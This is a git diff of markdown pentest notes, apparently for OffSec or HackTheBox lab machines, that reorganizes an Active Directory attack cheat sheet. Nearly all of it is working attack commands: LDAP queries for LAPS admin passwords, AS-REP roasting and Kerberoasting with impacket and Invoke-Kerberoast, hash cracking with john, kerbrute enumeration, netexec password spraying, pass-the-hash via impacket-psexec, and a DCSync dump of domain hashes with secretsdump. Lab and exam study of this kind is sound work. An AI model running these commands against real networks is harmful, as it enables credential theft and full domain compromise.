@@ -127,22 +127,22 @@ or  when you don't have user info
 - `ldapsearch -H ldap://192.168.241.122 -x -b"DC=hutch,DC=offsec"`
 - `ldapsearch -x -H ldap://192.168.241.122 -D 'hutch\username' -w 'password' -b 'dc=hutch,dc=offsec' "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd`
 
+
 ```
  GetNPUsers.py DC1.DC2/ -dc-ip $IP
 
+ ### get user info from AD 
  impacket-GetUserSPNs -request -dc-ip <domain url or ip> <domain host name>   (as anonymouse user request)
  e.g. GetNPUsers.py htb.local/ -dc-ip forest.htb -request
 
  impacket-GetUserSPNs -request -dc-ip 172.16.214.10 MEDTECH.com/leon (PWD: rabbit:))    
  --> get administartor hash info
- 
  john --wordlist=/usr/share/wordlists/rockyou.txt admin.txt  to crack hash
-  
+
+### Try kerbrute   
 kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
-impacket-psexec <domain>/administrator:"<password>"@192.168.246.189
-impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4178747494 joe@172.16.206.11
-
+### Use username, password or hash info
 netexec <target(s)> -u username -p password --continue-on-success
 netexec <target(s)> -u username -p password --local-auth
 netexec <target(s)> -u ~/file_containing_usernames -p ~/file_containing_passwords 
@@ -152,10 +152,11 @@ powershell -ep bypass
 PS C:\Users\Public> import-module ./Invoke-Kerberoast.ps1
 PS C:\Users\Public> Invoke-Kerberoast -erroraction silentlycontinue -OutputFormat Hashcat | Select-Object Hash | Out-File -filepath hash.txt -Width 8000
 
-```
- 
-### dcsync
-```
+### Use admin NTLM hashes to authenticate/login to the target.
+impacket-psexec <domain>/administrator:"<password>"@192.168.246.189
+impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4178747494 joe@172.16.206.11
+
+### After pwnd DC, dcsync to dump hash info
 # -just-dc: Extract only NTDS.DIT (NTLM hashes and kerberos keys).
 impacket-secretsdump -just-dc example.local/username:password@<dc-ip>
 # -just-dc-ntlm: Extract only NTDS.DIT data (NTLM hashes only).
